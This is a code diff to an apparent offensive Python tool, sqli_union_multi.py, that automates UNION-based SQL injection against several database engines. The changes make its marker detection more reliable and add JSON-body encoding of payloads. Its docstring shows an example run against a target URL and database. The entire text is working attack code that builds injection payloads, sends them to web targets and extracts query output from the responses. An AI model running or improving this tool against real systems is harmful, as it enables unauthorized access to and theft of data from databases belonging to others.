@@ -14,18 +14,20 @@ Examples:
   python3 sqli_union_multi.py --engine mssql --url 'http://host/x?sku=*' --cols 3 --vis 2 --db corp
 * marks the injection point; string -> --prefix ' , numeric -> --prefix ' '.
 """
-import requests, re, sys, argparse, html
+import requests, re, sys, argparse, html, json
 from urllib.parse import quote
 try: requests.packages.urllib3.disable_warnings()
 except Exception: pass
 
 RX = re.compile(r"ST4RT(.*?)3ND3", re.S)
+# The markers are assembled by the database, so a page that echoes the payload back
+# never contains them: only real query output does.
 CONCAT = {
-    "mysql":    "concat('ST4RT',({e}),'3ND3')",
-    "postgres": "'ST4RT'||({e})||'3ND3'",
-    "mssql":    "'ST4RT'+({e})+'3ND3'",
-    "oracle":   "'ST4RT'||({e})||'3ND3'",
-    "sqlite":   "'ST4RT'||({e})||'3ND3'",
+    "mysql":    "concat('ST4','RT',({e}),'3N','D3')",
+    "postgres": "'ST4'||'RT'||({e})||'3N'||'D3'",
+    "mssql":    "'ST4'+'RT'+({e})+'3N'+'D3'",
+    "oracle":   "'ST4'||'RT'||({e})||'3N'||'D3'",
+    "sqlite":   "'ST4'||'RT'||({e})||'3N'||'D3'",
 }
 FROMCL = {"oracle": " FROM dual"}
 
@@ -80,12 +82,18 @@ def headers_from(args):
     if args.cookie: h["Cookie"] = args.cookie
     return h
 
+def body_encode(data, payload):
+    """URL-encode for form bodies; JSON-escape when the body is JSON."""
+    if data.lstrip()[:1] in ("{", "["):
+        return json.dumps(payload)[1:-1]
+    return quote(payload, safe="")
+
 def send(args, payload):
     url, data, params = args.url, args.data, None
     if "*" in url:
         url = url.replace("*", quote(payload, safe=""))
     elif data and "*" in data:
-        data = data.replace("*", quote(payload, safe=""))
+        data = data.replace("*", body_encode(data, payload))
     elif data:
         data = re.sub(r'((^|&)' + re.escape(args.param) + r'=)[^&]*',
                       lambda m: m.group(1) + quote(payload, safe=""), data)
@@ -102,7 +110,7 @@ def fetch(args, text_expr):
     wrapped = CONCAT[args.engine].replace("{e}", "(" + text_expr + ")")
     items = [wrapped if i == args.vis else "NULL" for i in range(1, args.cols + 1)]
     core = "UNION SELECT " + ",".join(items) + FROMCL.get(args.engine, "")
-    payload = " ".join(x for x in [args.prefix, core, args.suffix] if x).strip()
+    payload = " ".join(x for x in [args.prefix, core, args.suffix] if x).rstrip()
     m = RX.search(send(args, payload))
     if not m:
         sys.stderr.write("[!] no reflection. Check --cols/--vis/--prefix. Payload:\n  " + payload + "\n")
